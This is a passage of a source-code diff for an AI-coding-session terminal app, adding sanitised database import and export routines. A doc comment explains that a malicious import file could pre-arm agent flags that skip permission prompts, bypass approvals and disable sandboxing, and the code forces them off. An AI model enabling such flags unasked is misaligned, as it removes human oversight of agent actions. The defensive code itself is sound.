+fn strip_control_chars(s: &str) -> String {
+    let mut out = String::new()
+    for c in s.chars() {
+        if !c.is_control() {
+            out.push(c)
+        }
+    }
+    out
+}
+
+fn strip_opt(v: &Option<String>) -> Option<String> {
+    match v {
+        Some(s) => Some(strip_control_chars(s))
+        None => None
+    }
+}
+
+/// Apply an envelope to the live DB. Replace mode wipes first then preserves
+/// PKs; merge mode generates new PKs and dedupes by natural key.
+///
+/// FK invariants: in merge mode, each session's `project_id` is rewritten to
+/// the matching project's id, and each supporting terminal's `session_id` to
+/// the matching session's id (skipped if the session couldn't be
+/// reconstituted — no `external_id` to match on).
+///
+/// Security: every imported project's `auto_accept` is forced to `false`
+/// regardless of mode. A malicious envelope could otherwise pre-arm
+/// `--dangerously-skip-permissions` (Claude) / `--allow-all-tools` (Copilot)
+/// / `--dangerously-bypass-approvals-and-sandbox` (Codex), silently launched
+/// by the next resume command. Users must re-enable it manually.
+/// Imported *sessions* get the same clear: the column only drives the tab
+/// badge, is re-derived from the (now-cleared) project setting on resume,
+/// so carrying the envelope's value forward could only mislabel a tab.
+///
+/// Caller tears down PTYs and writes config to disk.
+pub fn apply_envelope(db: &Database, env: &mut ExportEnvelope, mode: &str) -> Result<
+    ImportSummary,
+    sqlite::Error,
+> {
+    // Force-clear once here so every mode inherits the invariant without
+    // each branch remembering it. See doc-comment above for the threat model.
+    for p in env.db.projects.iter_mut() {
+        p.auto_accept = false
+    }
+    let now = DateTime::from_system_time_utc(SystemTime::now())
+    for s in env.db.sessions.iter_mut() {
+        s.auto_accept = false
+        // No imported row is a live process on this machine: a foreign pid
+        // could collide with a real one, and a status that claims otherwise
+        // plants a session the UI treats as permanently running. A status
+        // that already reflects an outcome (Ended/Crashed/Unknown) is left
+        // alone — it's true regardless of import.
+        s.pid = None
+        match s.status {
+            SessionStatus::Active => s.status = SessionStatus::Ended
+            SessionStatus::WaitingForInput => s.status = SessionStatus::Ended
+            _ => {}
+        }
+        s.started_at = clamp_future(s.started_at.clone(), now.clone())
+        s.ended_at = s.ended_at.clone().map(fn(t) { clamp_future(t, now.clone()) })
+        s.title = strip_opt(&s.title)
+        s.model = strip_opt(&s.model)
+        s.input_tokens = clamp_imported_tokens(s.input_tokens)
+        s.output_tokens = clamp_imported_tokens(s.output_tokens)
+        s.cached_tokens = clamp_imported_tokens(s.cached_tokens)
+        s.cache_write_tokens = clamp_imported_tokens(s.cache_write_tokens)
+        s.subagent_tokens = clamp_imported_tokens(s.subagent_tokens)
+    }
+    if let Some(h) = &mut env.db.usage_history {
+        for r in h.model_usage.iter_mut() {
+            r.model = strip_control_chars(&r.model.clone())
+            r.input = clamp_imported_tokens(r.input)
+            r.output = clamp_imported_tokens(r.output)
+            r.cached = clamp_imported_tokens(r.cached)
+            r.cache_write = clamp_imported_tokens(r.cache_write)
+            r.cache_write_1h = clamp_imported_tokens(r.cache_write_1h)
+        }
+        for r in h.usage_samples.iter_mut() {
+            r.model = strip_control_chars(&r.model.clone())
+            r.tokens = clamp_imported_tokens(r.tokens)
+            r.input = clamp_imported_tokens(r.input)
+            r.output = clamp_imported_tokens(r.output)
+            r.cached = clamp_imported_tokens(r.cached)
+            r.cache_write = clamp_imported_tokens(r.cache_write)
+        }
+        for e in h.session_events.iter_mut() {
+            e.kind = strip_control_chars(&e.kind.clone())
+            e.detail = strip_opt(&e.detail)
+        }
+    }
+    apply_envelope_transactional(db, env, mode)
+}
+
+/// Consistent single-transaction snapshot for the backup exporter. All
+/// reads run in one read transaction so a concurrent write between them
+/// can't yield an FK-inconsistent backup.
+pub fn dump_all_for_backup(db: &Database) -> Result<BackupSnapshot, sqlite::Error> {
+    db.with_read_tx(
+        fn(tx) -> Result<BackupSnapshot, sqlite::Error> {
+            let projects = query_all(
+                tx,
+                "SELECT id, name, path, bg_color, terminal_theme, discovered, auto_accept, transcripts_enabled, notifications_mode, created_at, updated_at, workspace, archived FROM projects ORDER BY id ASC",
+                &[],
+                row_to_project,
+            )?
+            let favorites = query_all(
+                tx,
+                "SELECT pf.project_id FROM project_favorites pf JOIN projects p ON p.id = pf.project_id ORDER BY p.name ASC",
+                &[],
+                fn(r) { Ok(r.i64(0)) },
+            )?
+            let sessions_sql = format("SELECT {SESSION_COLUMNS} FROM sessions ORDER BY id ASC")
+            let sessions = query_all(tx, &sessions_sql, &[], row_to_session)?
+            let terminals = query_all(
+                tx,
+                "SELECT id, session_id, tmux_window, label, created_at FROM supporting_terminals ORDER BY id ASC",
+                &[],
+                fn(r) {
+                    let created_str = r.text(4)?
+                    let created_at = parse_db_timestamp(&created_str).unwrap_or_else(
+                        fn() { DateTime::from_system_time_utc(SystemTime::now()) },
+                    )
+                    Ok(
+                        SupportingTerminal {
+                            id: r.i64(0),
+                            session_id: r.i64(1),
+                            pty_key: r.text(2)?,
+                            label: r.text(3)?,
+                            created_at,
+                        },
+                    )
+                },
+            )?
+            let usage_history = dump_usage_history(tx)?
+            Ok((projects, favorites, sessions, terminals, usage_history))
+        },
+    )
+}
+
+/// Every `UsageHistory` row, inside the caller's snapshot transaction.
+fn dump_usage_history(conn: &sqlite::Connection) -> Result<UsageHistory, sqlite::Error> {
+    let model_usage = query_all(
+        conn,
+        "SELECT session_id, model, input, output, cached, cache_write, cache_write_1h FROM session_model_usage ORDER BY session_id, model",
+        &[],
+        fn(r) {
+            Ok(
+                ModelUsageRow {
+                    session_id: r.i64(0),
+                    model: r.text(1)?,
+                    input: r.i64(2),
+                    output: r.i64(3),
+                    cached: r.i64(4),
+                    cache_write: r.i64(5),
+                    cache_write_1h: r.i64(6),
+                },
+            )
+        },
+    )?
+    let usage_samples = query_all(
+        conn,
+        "SELECT session_id, bucket_start, model, tokens, input, output, cached, cache_write, cache_write_1h FROM session_usage_samples ORDER BY session_id, bucket_start, model",
+        &[],
+        fn(r) {
+            Ok(
+                UsageSampleRow {
+                    session_id: r.i64(0),
+                    bucket_start: r.i64(1),
+                    model: r.text(2)?,
+                    tokens: r.i64(3),
+                    input: r.i64(4),
+                    output: r.i64(5),
+                    cached: r.i64(6),
+                    cache_write: r.i64(7),
+                    cache_write_1h: r.i64(8),
+                },
+            )
+        },
+    )?
+    let session_events = query_all(
+        conn,
+        "SELECT session_id, kind, detail, at FROM session_events ORDER BY id",
+        &[],
+        fn(r) {
+            Ok(
+                SessionEventRow {
+                    session_id: r.i64(0),
+                    kind: r.text(1)?,
+                    detail: if r.is_null(2) {
+                        None
+                    } else {
+                        Some(r.text(2)?)
+                    },
+                    at: r.text(3)?,
+                },
+            )
+        },
+    )?
+    let response_usage = query_all(
+        conn,
+        "SELECT message_id, session_id, ts, model, input, output, cached, cache_write, cache_write_1h FROM response_usage ORDER BY session_id, message_id",
+        &[],
+        fn(r) {
+            Ok(
+                ResponseUsageRow {
+                    message_id: r.text(0)?,
+                    session_id: r.i64(1),
+                    ts: if r.is_null(2) {
+                        None
+                    } else {
+                        Some(r.i64(2))
+                    },
+                    model: match r.value(3)? {
+                        sqlite::Value::Text(t) => Some(t)
+                        _ => None
+                    },
+                    input: r.i64(4),
+                    output: r.i64(5),
+                    cached: r.i64(6),
+                    cache_write: r.i64(7),
+                    cache_write_1h: r.i64(8),
+                },
+            )
+        },
+    )?
+    let deleted = query_all(
+        conn,
+        "SELECT external_id, deleted_at FROM deleted_external_ids ORDER BY external_id",
+        &[],
+        fn(r) {
+            Ok(
+                Tombstone {
+                    external_id: r.text(0)?,
+                    deleted_at: r.text(1)?,
+                },
+            )
+        },
+    )?
+    let session_extras: Result<Vec<SessionExtraRow>, sqlite::Error> = conn.query_map_rows(
+        "SELECT id, title_is_user_set, reported_cost_cents FROM sessions
+          WHERE title_is_user_set <> 0 OR reported_cost_cents <> 0 ORDER BY id",
+        &[],
+        fn(r) {
+            Ok(
+                SessionExtraRow {
+                    session_id: r.i64(0),
+                    title_is_user_set: r.i64(1),
+                    reported_cost_cents: r.i64(2),
+                },
+            )
+        },
+    ).into_iter().collect()
+    Ok(
+        UsageHistory {
+            session_extras: session_extras?,
+            model_usage,
+            usage_samples,
+            session_events,
+            deleted_external_ids: deleted,
+            response_usage,
+        },
+    )
+}
+
+/// Restore the usage history of the sessions this import inserted.
+///
+/// `inserted` maps envelope session id to the row it became; rows for any
+/// other session (deduped onto an existing row, or absent) are skipped, so
+/// an existing session's ledger is never added to. Tombstones are only
+/// ever added, never cleared wholesale: a delete made on this machine is
+/// a decision the backup knew nothing about. The one exception is a
+/// session this import restored, whose own tombstone would shadow it.
+fn apply_usage_history(
+    tx: &sqlite::Connection,
+    env: &ExportEnvelope,
+    inserted: &Map<i64, i64>,
+) -> Result<(), sqlite::Error> {
+    match &env.db.usage_history {
+        Some(h) => {
+            for r in h.model_usage.iter() {
+                if let Some(sid) = inserted.get(&r.session_id) {
+                    let target = *sid
+                    tx.execute(
+                        "INSERT OR IGNORE INTO session_model_usage (session_id, model, input, output, cached, cache_write, cache_write_1h) VALUES (?1, ?2, ?3, ?4, ?5, ?6, ?7)",
+                        &[
+                            sqlite::Value::Integer(target),
+                            sqlite::Value::Text(r.model.clone()),
+                            sqlite::Value::Integer(r.input),
+                            sqlite::Value::Integer(r.output),
+                            sqlite::Value::Integer(r.cached),
+                            sqlite::Value::Integer(r.cache_write),
+                            sqlite::Value::Integer(r.cache_write_1h),
+                        ],
+                    )?
+                }
+            }
+            for r in h.usage_samples.iter() {
+                if let Some(sid) = inserted.get(&r.session_id) {
+                    let target = *sid
+                    tx.execute(
+                        "INSERT OR IGNORE INTO session_usage_samples (session_id, bucket_start, model, tokens, input, output, cached, cache_write, cache_write_1h) VALUES (?1, ?2, ?3, ?4, ?5, ?6, ?7, ?8, ?9)",
+                        &[
+                            sqlite::Value::Integer(target),
+                            sqlite::Value::Integer(r.bucket_start),
+                            sqlite::Value::Text(r.model.clone()),
+                            sqlite::Value::Integer(r.tokens),
+                            sqlite::Value::Integer(r.input),
+                            sqlite::Value::Integer(r.output),
+                            sqlite::Value::Integer(r.cached),
+                            sqlite::Value::Integer(r.cache_write),
+                            sqlite::Value::Integer(r.cache_write_1h),
+                        ],
+                    )?
+                }
+            }
+            for e in h.session_events.iter() {
+                if let Some(sid) = inserted.get(&e.session_id) {
+                    let target = *sid
+                    tx.execute(
+                        "INSERT INTO session_events (session_id, kind, detail, at) VALUES (?1, ?2, ?3, ?4)",
+                        &[
+                            sqlite::Value::Integer(target),
+                            sqlite::Value::Text(e.kind.clone()),
+                            opt_text(e.detail.clone()),
+                            sqlite::Value::Text(e.at.clone()),
+                        ],
+                    )?
+                }
+            }
+            for x in h.session_extras.iter() {
+                if let Some(sid) = inserted.get(&x.session_id) {
+                    tx.execute(
+                        "UPDATE sessions SET title_is_user_set = ?1, reported_cost_cents = ?2 WHERE id = ?3",
+                        &[
+                            sqlite::Value::Integer(
+                                if x.title_is_user_set != 0 {
+                                    1
+                                } else {
+                                    0
+                                },
+                            ),
+                            sqlite::Value::Integer(clamp_imported_tokens(x.reported_cost_cents)),
+                            sqlite::Value::Integer(*sid),
+                        ],
+                    )?
+                }
+            }
+            for t in h.deleted_external_ids.iter() {
+                tx.execute(
+                    "INSERT OR IGNORE INTO deleted_external_ids (external_id, deleted_at) VALUES (?1, ?2)",
+                    &[
+                        sqlite::Value::Text(t.external_id.clone()),
+                        sqlite::Value::Text(t.deleted_at.clone()),
+                    ],
+                )?
+            }
+            for r in h.response_usage.iter() {
+                if let Some(sid) = inserted.get(&r.session_id) {
+                    let target = *sid
+                    tx.execute(
+                        "INSERT OR IGNORE INTO response_usage (message_id, session_id, ts, model, input, output, cached, cache_write, cache_write_1h) VALUES (?1, ?2, ?3, ?4, ?5, ?6, ?7, ?8, ?9)",
+                        &[
+                            sqlite::Value::Text(r.message_id.clone()),
+                            sqlite::Value::Integer(target),
+                            opt_int(r.ts),
+                            opt_text(r.model.clone()),
+                            sqlite::Value::Integer(r.input),
+                            sqlite::Value::Integer(r.output),
+                            sqlite::Value::Integer(r.cached),
+                            sqlite::Value::Integer(r.cache_write),
+                            sqlite::Value::Integer(r.cache_write_1h),
+                        ],
+                    )?
+                }
+            }
+        }
+        // An envelope older than the ledger: every session then had one
+        // model, so the flat totals attribute exactly — the same reseed the
+        // ledger's own migration ran.
+        None => {
+            for sid in inserted.values() {
+                let target = *sid
+                tx.execute(
+                    "INSERT OR IGNORE INTO session_model_usage (session_id, model, input, output, cached, cache_write) SELECT id, model, input_tokens, output_tokens, cached_tokens, cache_write_tokens FROM sessions WHERE id = ?1 AND model IS NOT NULL AND (input_tokens > 0 OR output_tokens > 0 OR cached_tokens > 0 OR cache_write_tokens > 0)",
+                    &[sqlite::Value::Integer(target)],
+                )?
+            }
+        }
+    }
+    for s in env.db.sessions.iter() {
+        if let Some(eid) = &s.external_id {
+            if inserted.contains_key(&s.id) {
+                tx.execute(
+                    "DELETE FROM deleted_external_ids WHERE external_id = ?1",
+                    &[sqlite::Value::Text(eid.clone())],
+                )?
+            }
+        }
+    }
+    Ok(())
+}
+
+/// Atomic apply-envelope implementation: every write in the import lands in
+/// one transaction, so any error rolls back to the pre-call state.
+///
+/// `summary` is counted up outside the transaction and returned only after
+/// the commit succeeds — a rolled-back import must not report rows it did
+/// not keep. Shiba closures cannot mutate a captured `&mut`, so the counts
+/// travel back in the closure's return tuple instead.
+///
+/// The transaction is driven manually on a borrowed checkout rather than
+/// through `db.with_tx`: that helper's closure must own its captures, which
+/// forced cloning the whole envelope (every project/session/history row)
+/// into the closure — doubling the import's peak memory for no reason.
+pub fn apply_envelope_transactional(db: &Database, env: &ExportEnvelope, mode: &str) -> Result<
+    ImportSummary,
+    sqlite::Error,
+> {
+    let conn = db.conn()?
+    if let Err(e) = conn.exec("BEGIN IMMEDIATE") {
+        db.pool.put(conn)
+        return Err(e)
+    }
+    let counts = match apply_envelope_stmts(&conn, env, mode) {
+        Ok(counts) => {
+            match conn.exec("COMMIT;") {
+                Ok(()) => counts
+                Err(e) => {
+                    let _ = conn.exec("ROLLBACK;")
+                    db.pool.put(conn)
+                    return Err(e)
+                }
+            }
+        }
+        Err(e) => {
+            let _ = conn.exec("ROLLBACK;")
+            db.pool.put(conn)
+            return Err(e)
+        }
+    }
+    db.pool.put(conn)
+    let summary = ImportSummary {
+        projects_added: counts.0,
+        favorites_added: counts.1,
+        sessions_added: counts.2,
+        supporting_terminals_added: counts.3,
+        mode_used: mode.to_string(),
+        pre_import_backup: None,
+    }
+    // Replace truncates `projects`, cascading the rollup away; merge writes
+    // samples without the incremental maintenance. Either way the rollup is
+    // a cache over the samples this import just restored.
+    // The import transaction has committed; the rollup is a derived cache
+    // over the samples just restored, so a rebuild failure must not
+    // report a committed import as failed.
+    if let Err(e) = db.rebuild_usage_daily() {
+        eprintln("shibaterm: import committed but the usage rollup rebuild failed ({})", e.message)
+    }
+    Ok(summary)
+}
+
+type ApplyCounts = (usize, usize, usize, usize)
+
+/// Trimmed, clamped, and free of control characters other than newline and
+/// tab: templates and prompts are typed into terminals.
+fn clean_text(s: &str, max: usize) -> String {
+    let mut out = String::new()
+    for c in s.trim().chars() {
+        if !c.is_control() || c == '\n' || c == '\t' {
+            out.push(c)
+        }
+    }
+    let mut cut = String::new()
+    for c in out.chars().take(max) {
+        cut.push(c)
+    }
+    cut
+}
+
+fn clean_opt(v: &Option<String>, max: usize) -> Option<String> {
+    let cleaned = clean_text(v.as_deref()?, max)
+    if cleaned.is_empty() {
+        None
+    } else {
+        Some(cleaned)
+    }
+}
+
+/// Add the envelope's templates and presets. Both modes only add: an existing
+/// name (preset: identical configuration) or a full list skips the row.
+fn apply_library(tx: &sqlite::Connection, env: &ExportEnvelope) -> Result<(), sqlite::Error> {
+    if let Some(templates) = &env.db.prompt_templates {
+        for t in templates.iter() {
+            let name = clean_text(&strip_control_chars(&t.name), TEMPLATE_NAME_LEN_LIMIT)
+            let body = clean_text(&t.body, TEMPLATE_BODY_LEN_LIMIT)
+            if name.is_empty() || body.is_empty() {
+                continue
+            }
+            tx.execute(
+                "INSERT OR IGNORE INTO prompt_templates (name, body, created_at, updated_at) SELECT ?1, ?2, COALESCE(NULLIF(?3, ''), datetime('now')), COALESCE(NULLIF(?4, ''), datetime('now')) WHERE (SELECT COUNT(*) FROM prompt_templates) < ?5",
+                &[
+                    sqlite::Value::Text(name),
+                    sqlite::Value::Text(body),
+                    sqlite::Value::Text(t.created_at.clone()),
+                    sqlite::Value::Text(t.updated_at.clone()),
+                    sqlite::Value::Integer(PROMPT_TEMPLATE_LIMIT as i64),
+                ],
+            )?
+        }
+    }
+    if let Some(presets) = &env.db.session_presets {
+        for p in presets.iter() {
+            let row = NewSessionPreset {
+                scope: p.scope.clone(),
+                path: p.path.clone(),
+                tools: strip_control_chars(&p.tools),
+                branch: clean_opt(&p.branch, 200),
+                remote_host: clean_opt(&p.remote_host, 200),
+                prompt: clean_opt(&p.prompt, PRESET_PROMPT_LEN_LIMIT),
+            }
+            if (row.scope != SCOPE_NEW && row.scope != SCOPE_FANOUT) ||
+                row.tools.trim().is_empty() {
+                continue
+            }
+            tx.execute(
+                "INSERT OR IGNORE INTO session_presets (scope, signature, path, tools, branch, remote_host, prompt, used_at) SELECT ?1, ?2, ?3, ?4, ?5, ?6, ?7, COALESCE(NULLIF(?8, ''), datetime('now')) WHERE (SELECT COUNT(*) FROM session_presets WHERE scope = ?1) < ?9",
+                &[
+                    sqlite::Value::Text(row.scope.clone()),
+                    sqlite::Value::Text(signature(&row)),
+                    sqlite::Value::Text(row.path.clone()),
+                    sqlite::Value::Text(row.tools.clone()),
+                    opt_text(row.branch.clone()),
+                    opt_text(row.remote_host.clone()),
+                    opt_text(row.prompt.clone()),
+                    sqlite::Value::Text(p.used_at.clone()),
+                    sqlite::Value::Integer(PRESET_LIMIT_PER_SCOPE as i64),
+                ],
+            )?
+        }
+    }
+    Ok(())
+}
+
+/// Statement body of `apply_envelope_transactional`. Takes the connection,
+/// not `&Database`: SQL is inlined here rather than reusing `db.*` helpers
+/// because each borrows its own pooled connection, and work split across
+/// two handles isn't atomic no matter what wraps the caller.
+fn apply_envelope_stmts(tx: &sqlite::Connection, env: &ExportEnvelope, mode: &str) -> Result<
+    ApplyCounts,
+    sqlite::Error,
+> {
+    let mut projects_added: usize = 0
+    let mut favorites_added: usize = 0
+    let mut sessions_added: usize = 0
+    let mut terminals_added: usize = 0
+    if mode == "replace" {
+        // FK-safe truncate of every user-data table. Same order as
+        // `Database::truncate_all_user_data`; inlined so it shares the
+        // outer transaction.
+        tx.execute("DELETE FROM supporting_terminals", &[])?
+        tx.execute("DELETE FROM active_panes", &[])?
+        tx.execute("DELETE FROM sessions", &[])?
+        tx.execute("DELETE FROM project_favorites", &[])?
+        // `deleted_external_ids` survives: see `apply_usage_history`.
+        tx.execute("DELETE FROM projects", &[])?
+        // Reset AUTOINCREMENT counters so later inserts don't sit
+        // beyond the highest imported id. `sqlite_sequence` may be
+        // absent in a brand-new DB — best-effort.
+        let _ = tx.execute("DELETE FROM sqlite_sequence", &[])
+        // Plain INSERTs (no OR IGNORE) so a malformed envelope with
+        // duplicate PKs surfaces as an error instead of silently
+        // dropping rows; the surrounding transaction then rolls back
+        // the truncate too.
+        for p in env.db.projects.iter() {
+            // Preserve the source timestamps byte-for-byte; only synthesize
+            // `datetime('now')` when the envelope carries None (an older
+            // export predating these fields).
+            tx.execute(
+                "INSERT INTO projects (id, name, path, bg_color, terminal_theme, discovered, auto_accept, transcripts_enabled, notifications_mode, created_at, updated_at, workspace, archived) VALUES (?1, ?2, ?3, ?4, ?5, ?6, ?7, ?8, ?9, COALESCE(?10, datetime('now')), COALESCE(?11, datetime('now')), ?12, ?13)",
+                &[
+                    sqlite::Value::Integer(p.id),
+                    sqlite::Value::Text(p.name.clone()),
+                    sqlite::Value::Text(p.path.clone()),
+                    opt_text(p.bg_color.clone()),
+                    opt_text(p.terminal_theme.clone()),
+                    sqlite::Value::Integer(
+                        if p.discovered {
+                            1
+                        } else {
+                            0
+                        },
+                    ),
+                    sqlite::Value::Integer(
+                        if p.auto_accept {
+                            1
+                        } else {
+                            0
+                        },
+                    ),
+                    opt_bool_text(
+                        p.transcripts_enabled.map(
+                            fn(v) {
+                                if v {
+                                    1
+                                } else {
+                                    0
+                                }
+                            },
+                        ),
+                        p.transcripts_enabled.is_some(),
+                    ),
+                    opt_text(p.notifications_mode.map(fn(m) { m.as_str().to_string() })),
+                    opt_text(p.created_at.clone()),
+                    opt_text(p.updated_at.clone()),
+                    opt_text(p.workspace.clone()),
+                    sqlite::Value::Integer(
+                        if p.archived {
+                            1
+                        } else {
+                            0
+                        },
+                    ),
+                ],
+            )?
+            projects_added += 1
+        }
+        for fav in env.db.favorites.iter() {
+            tx.execute(
+                "INSERT INTO project_favorites (project_id) VALUES (?1)",
+                &[sqlite::Value::Integer(*fav)],
+            )?
+            favorites_added += 1
+        }
+        // Replace preserves the envelope's `id`; `auto_accept` binds
+        // the literal 0 `apply_envelope` force-clears it to. Every
+        // other column comes from `IMPORTED_SESSION_COLUMNS`.
+        let columns = IMPORTED_SESSION_COLUMNS.join(", ")
+        let sql = format(
+            "INSERT INTO sessions (id, auto_accept, {columns}) VALUES (?1, 0, {})",
+            placeholders(IMPORTED_SESSION_COLUMNS.len(), 2),
+        )
+        // A hand-edited envelope can repeat an external_id; the
+        // unique index would otherwise abort the whole import with a
+        // raw SQLite error naming no row. Refuse it up front, naming
+        // the id, rather than half-applying the envelope.
+        let mut seen_external_ids: Set<String> = Set::new()
+        for s in env.db.sessions.iter() {
+            if let Some(eid) = &s.external_id {
+                if !seen_external_ids.insert(eid.clone()) {
+                    return Err(
+                        db_err(
+                            &format(
+                                "the envelope names external_id {} more than once",
+                                debug_str(eid),
+                            ),
+                        ),
+                    )
+                }
+            }
+        }
+        for s in env.db.sessions.iter() {
+            let mut values: Vec<sqlite::Value> = Vec::new()
+            values.push(sqlite::Value::Integer(s.id))
+            for v in imported_session_values(s, s.project_id).iter() {
+                values.push(v.clone())
+            }
+            tx.execute(&sql, &values)?
+            sessions_added += 1
+        }
+        // Restored after every row exists, not in the INSERT above:
+        // it references `sessions(id)` with `foreign_keys=ON`, so a
+        // fork whose parent isn't inserted yet would fail the
+        // constraint. A second pass avoids depending on envelope order.
+        for s in env.db.sessions.iter() {
+            if let Some(parent) = s.parent_session_id {
+                tx.execute(
+                    "UPDATE sessions SET parent_session_id = ?1 WHERE id = ?2",
+                    &[sqlite::Value::Integer(parent), sqlite::Value::Integer(s.id)],
+                )?
+            }
+        }
+        let mut identity: Map<i64, i64> = Map::new()
+        for s in env.db.sessions.iter() {
+            identity.insert(s.id, s.id)
+        }
+        apply_usage_history(tx, env, &identity)?
+        for t in env.db.supporting_terminals.iter() {
+            tx.execute(
+                "INSERT INTO supporting_terminals (id, session_id, tmux_window, label) VALUES (?1, ?2, ?3, ?4)",
+                &[
+                    sqlite::Value::Integer(t.id),
+                    sqlite::Value::Integer(t.session_id),
+                    sqlite::Value::Text(t.pty_key.clone()),
+                    sqlite::Value::Text(t.label.clone()),
+                ],
+            )?
+            terminals_added += 1
+        }
+    } else if mode == "merge" {
+        // Build path → id map of existing projects so we can dedupe.
+        let existing = query_all(
+            tx,
+            "SELECT path, id FROM projects",
+            &[],
+            fn(r) { Ok((r.text(0)?, r.i64(1))) },
+        )?
+        let mut existing_by_path: Map<String, i64> = Map::new()
+        for (path, id) in existing.iter() {
+            existing_by_path.insert(path.clone(), *id)
+        }
+        // Map source-project-id → resolved-project-id (live or freshly inserted).
+        let mut project_id_map: Map<i64, i64> = Map::new()
+        for p in env.db.projects.iter() {
+            let resolved_id = match existing_by_path.get(&p.path) {
+                Some(existing_id) => {
+                    // Existing project — never overwrite user-set fields.
+                    *existing_id
+                }
+                None => {
+                    // Upsert by path (mirror of `Database::upsert_project`).
+                    tx.execute(
+                        "INSERT INTO projects (name, path, bg_color, discovered, updated_at) VALUES (?1, ?2, ?3, ?4, datetime('now')) ON CONFLICT(path) DO UPDATE SET name = excluded.name, bg_color = excluded.bg_color, discovered = excluded.discovered, updated_at = datetime('now')",
+                        &[
+                            sqlite::Value::Text(p.name.clone()),
+                            sqlite::Value::Text(p.path.clone()),
+                            opt_text(p.bg_color.clone()),
+                            sqlite::Value::Integer(
+                                if p.discovered {
+                                    1
+                                } else {
+                                    0
+                                },
+                            ),
+                        ],
+                    )?
+                    tx.execute(
+                        "UPDATE projects SET workspace = ?1, archived = ?2 WHERE path = ?3",
+                        &[
+                            opt_text(p.workspace.clone()),
+                            sqlite::Value::Integer(
+                                if p.archived {
+                                    1
+                                } else {
+                                    0
+                                },
+                            ),
+                            sqlite::Value::Text(p.path.clone()),
+                        ],
+                    )?
+                    let new_id = tx.query_row(
+                        "SELECT id FROM projects WHERE path = ?1",
+                        &[sqlite::Value::Text(p.path.clone())],
+                        fn(r) { Ok(r.i64(0)) },
+                    )?
+                    if let Some(theme) = &p.terminal_theme {
+                        tx.execute(
+                            "UPDATE projects SET terminal_theme = ?1, updated_at = datetime('now') WHERE id = ?2",
+                            &[sqlite::Value::Text(theme.clone()), sqlite::Value::Integer(new_id)],
+                        )?
+                    }
+                    if let Some(enabled) = p.transcripts_enabled {
+                        tx.execute(
+                            "UPDATE projects SET transcripts_enabled = ?1, updated_at = datetime('now') WHERE id = ?2",
+                            &[
+                                sqlite::Value::Integer(
+                                    if enabled {
+                                        1
+                                    } else {
+                                        0
+                                    },
+                                ),
+                                sqlite::Value::Integer(new_id),
+                            ],
+                        )?
+                    }
+                    if let Some(m) = &p.notifications_mode {
+                        tx.execute(
+                            "UPDATE projects SET notifications_mode = ?1, updated_at = datetime('now') WHERE id = ?2",
+                            &[
+                                sqlite::Value::Text(m.as_str().to_string()),
+                                sqlite::Value::Integer(new_id),
+                            ],
+                        )?
+                    }
+                    if p.auto_accept {
+                        tx.execute(
+                            "UPDATE projects SET auto_accept = 1, updated_at = datetime('now') WHERE id = ?1",
+                            &[sqlite::Value::Integer(new_id)],
+                        )?
+                    }
+                    projects_added += 1
+                    new_id
+                }
+            }
+            project_id_map.insert(p.id, resolved_id)
+        }
+        // Favourites: dedupe by project_id. Pre-load the existing set
+        // once so the per-row check is a set lookup.
+        let fav_rows = query_all(
+            tx,
+            "SELECT project_id FROM project_favorites",
+            &[],
+            fn(r) { Ok(r.i64(0)) },
+        )?
+        let mut existing_favs: Set<i64> = Set::new()
+        for fav in fav_rows.iter() {
+            existing_favs.insert(*fav)
+        }
+        for src_fav in env.db.favorites.iter() {
+            if let Some(resolved) = project_id_map.get(src_fav) {
+                if !existing_favs.contains(resolved) {
+                    tx.execute(
+                        "INSERT OR IGNORE INTO project_favorites (project_id) VALUES (?1)",
+                        &[sqlite::Value::Integer(*resolved)],
+                    )?
+                    favorites_added += 1
+                }
+            }
+        }
+        // Sessions: dedupe by external_id when present — one
+        // prepared statement instead of N+1 round-trips.
+        let ext_rows = query_all(
+            tx,
+            "SELECT external_id, id FROM sessions WHERE external_id IS NOT NULL",
+            &[],
+            fn(r) { Ok((r.text(0)?, r.i64(1))) },
+        )?
+        let mut existing_external_ids: Map<String, i64> = Map::new()
+        for (eid, id) in ext_rows.iter() {
+            existing_external_ids.insert(eid.clone(), *id)
+        }
+        // session_id → resolved_session_id for supporting-terminal FK rewrite.
+        let mut session_id_map: Map<i64, i64> = Map::new()
+        // The subset of `session_id_map` this import actually
+        // created. The fork pass below writes only these: a session
+        // that deduped onto an existing row is an existing row, and
+        // merge leaves those untouched.
+        let mut inserted_ids: Map<i64, i64> = Map::new()
+        // Merge lets SQLite allocate the id — every other column is
+        // the same set replace restores, since a merged row is no
+        // less of a restore than a replaced one.
+        let columns = IMPORTED_SESSION_COLUMNS.join(", ")
+        let sql = format(
+            "INSERT INTO sessions (auto_accept, {columns}) VALUES (0, {})",
+            placeholders(IMPORTED_SESSION_COLUMNS.len(), 1),
+        )
+        for s in env.db.sessions.iter() {
+            let Some(id) = project_id_map.get(&s.project_id) else {
+                // orphan — shouldn't happen, drop silently
+                continue
+            }
+            let project_id = *id
+            let mut deduped = false
+            if let Some(eid) = &s.external_id {
+                if let Some(existing_id) = existing_external_ids.get(eid) {
+                    // Duplicate — rewrite the source's session id to the
+                    // destination's existing row so attached supporting
+                    // terminals land on the right row instead of being
+                    // dropped or producing a second copy.
+                    session_id_map.insert(s.id, *existing_id)
+                    deduped = true
+                }
+            }
+            if deduped {
+                continue
+            }
+            tx.execute(&sql, &imported_session_values(s, project_id))?
+            let new_id = tx.last_insert_rowid()
+            session_id_map.insert(s.id, new_id)
+            inserted_ids.insert(s.id, new_id)
+            // Registered immediately: a second envelope session naming
+            // the same external_id must dedupe onto this row instead of
+            // hitting the unique index and rolling back the import.
+            if let Some(eid) = &s.external_id {
+                existing_external_ids.insert(eid.clone(), new_id)
+            }
+            sessions_added += 1
+        }
+        // Second pass, for the same FK reason as replace mode — and
+        // through `session_id_map`, since merge renumbered every row.
+        // A parent that deduped to an existing row resolves to that
+        // row; a parent absent from the envelope leaves the fork
+        // unattached rather than pointing at someone else's session.
+        for s in env.db.sessions.iter() {
+            if let Some(parent) = s.parent_session_id {
+                if let Some(new_id) = inserted_ids.get(&s.id) {
+                    if let Some(new_parent) = session_id_map.get(&parent) {
+                        tx.execute(
+                            "UPDATE sessions SET parent_session_id = ?1 WHERE id = ?2",
+                            &[sqlite::Value::Integer(*new_parent), sqlite::Value::Integer(*new_id)],
+                        )?
+                    }
+                }
+            }
+        }
+        apply_usage_history(tx, env, &inserted_ids)?
+        // Supporting terminals: dedupe by (session_id, pty_key).
+        let term_rows = query_all(
+            tx,
+            "SELECT session_id, tmux_window FROM supporting_terminals",
+            &[],
+            fn(r) { Ok((r.i64(0), r.text(1)?)) },
+        )?
+        let mut existing_terms: Set<(i64, String)> = Set::new()
